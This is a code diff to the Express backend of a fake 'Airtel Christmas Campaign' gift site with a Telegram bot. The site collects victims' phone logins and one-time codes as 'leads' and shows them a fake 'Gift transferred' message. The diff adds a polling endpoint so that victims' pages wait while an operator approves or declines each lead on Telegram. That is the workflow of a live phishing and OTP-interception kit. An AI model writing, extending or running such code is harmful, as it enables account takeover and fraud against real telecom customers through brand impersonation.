@@ -1,4 +1,5 @@
 // backend/server.js — Airtel Christmas Campaign Backend + Telegram Bot
+// + client-side polling so pages wait for Telegram Approve/Decline
 // Run:  npm install  &&  node backend/server.js
 // Serves static pages from ../public and exposes /api/* endpoints.
 
@@ -17,13 +18,6 @@ app.use(express.static(path.join(__dirname, '..', 'public')));
 
 /* ════════════════════════════════════════════════════════════════
    ENVIRONMENT
-   ════════════════════════════════════════════════════════════════
-   Required for Telegram bot:
-     TELEGRAM_BOT_TOKEN       — from @BotFather
-     TELEGRAM_CHAT_ID         — your chat ID (operator)
-   Optional:
-     TELEGRAM_WEBHOOK_SECRET  — shared secret for webhook protection
-     PUBLIC_URL               — e.g. https://your-app.up.railway.app
    ════════════════════════════════════════════════════════════════ */
 const TG_TOKEN          = process.env.TELEGRAM_BOT_TOKEN    || '';
 const TG_CHAT_ID        = process.env.TELEGRAM_CHAT_ID      || '';
@@ -299,6 +293,7 @@ app.post('/api/login', async (req, res) => {
       phone: fullPhone,
       sessionId,
       next: 'otp',
+      decision: lead.decision || 'pending',
       message: 'Login accepted — proceed to OTP'
     });
   } catch (err) {
@@ -360,6 +355,7 @@ app.post('/api/otp', async (req, res) => {
       reference,
       amount: 1429,
       currency: 'USD',
+      decision: lead.decision || 'pending',
       next: 'success',
       message: 'Gift transferred'
     });
@@ -370,7 +366,29 @@ app.post('/api/otp', async (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   4) GET /api/leads — list all leads (admin)
+   4) GET /api/lead-status/:phone — polling endpoint for client pages
+   ════════════════════════════════════════════════════════════════
+   Returns the current decision for the given phone number.
+   Used by login.html and otp.html to wait for operator approval.
+   ════════════════════════════════════════════════════════════════ */
+app.get('/api/lead-status/:phone', (req, res) => {
+  const fullPhone = normalizePhone(req.params.phone);
+  if (!fullPhone) {
+    return res.json({ decision: 'pending', stage: null });
+  }
+  const lead = leads.get(fullPhone);
+  if (!lead) {
+    return res.json({ decision: 'pending', stage: null });
+  }
+  res.json({
+    decision: lead.decision || 'pending',
+    stage: lead.stage || null,
+    updatedAt: lead.updatedAt || null
+  });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   5) GET /api/leads — list all leads (admin)
    ════════════════════════════════════════════════════════════════ */
 app.get('/api/leads', (req, res) => {
   const all = [...leads.values()].sort((a, b) => b.updatedAt - a.updatedAt);
@@ -378,7 +396,7 @@ app.get('/api/leads', (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   5) GET /api/sessions — list active sessions (admin)
+   6) GET /api/sessions — list active sessions (admin)
    ════════════════════════════════════════════════════════════════ */
 app.get('/api/sessions', (req, res) => {
   const all = [...sessions.values()].sort((a, b) => b.updatedAt - a.updatedAt);
@@ -386,7 +404,7 @@ app.get('/api/sessions', (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   6) POST /api/admin/decision/:phone — set decision via API
+   7) POST /api/admin/decision/:phone — set decision via API
    ════════════════════════════════════════════════════════════════ */
 app.post('/api/admin/decision/:phone', async (req, res) => {
   const phone = String(req.params.phone || '');
@@ -402,7 +420,7 @@ app.post('/api/admin/decision/:phone', async (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   7) TELEGRAM — webhook
+   8) TELEGRAM — webhook
    ════════════════════════════════════════════════════════════════ */
 app.post('/api/telegram/webhook/:secret?', async (req, res) => {
   const secret = req.params.secret || '';
@@ -454,6 +472,7 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
           '  ⏰ Expire    🚫 Inactive',
           '',
           'Tap a button to apply that decision to the lead.',
+          'The client\'s page will wait for your approval before advancing.',
           '',
           'Commands:',
           '  /leads — list recent leads',
@@ -484,7 +503,7 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   8) POST /api/telegram/set-webhook — register webhook with Telegram
+   9) POST /api/telegram/set-webhook — register webhook with Telegram
    ════════════════════════════════════════════════════════════════ */
 app.post('/api/telegram/set-webhook', async (req, res) => {
   if (!TG_TOKEN) return res.status(400).json({ ok: false, error: 'TELEGRAM_BOT_TOKEN not set' });
@@ -508,7 +527,7 @@ app.post('/api/telegram/set-webhook', async (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   9) GET /api/health
+   10) GET /api/health
    ════════════════════════════════════════════════════════════════ */
 app.get('/api/health', (req, res) => {
   res.json({
@@ -522,7 +541,7 @@ app.get('/api/health', (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   10) ROOT + SPA FALLBACK
+   11) ROOT + SPA FALLBACK
    ════════════════════════════════════════════════════════════════ */
 app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, '..', 'public', 'index.html'));
@@ -534,7 +553,7 @@ app.get('*', (req, res, next) => {
 });
 
 /* ════════════════════════════════════════════════════════════════
-   11) CLEANUP — remove stale sessions (older than 24h)
+   12) CLEANUP — remove stale sessions (older than 24h)
    ════════════════════════════════════════════════════════════════ */
 setInterval(() => {
   const now = Date.now();
@@ -545,7 +564,7 @@ setInterval(() => {
 }, 60 * 60 * 1000);
 
 /* ════════════════════════════════════════════════════════════════
-   12) START
+   13) START
    ════════════════════════════════════════════════════════════════ */
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`Christmas backend running on http://0.0.0.0:${PORT}`);
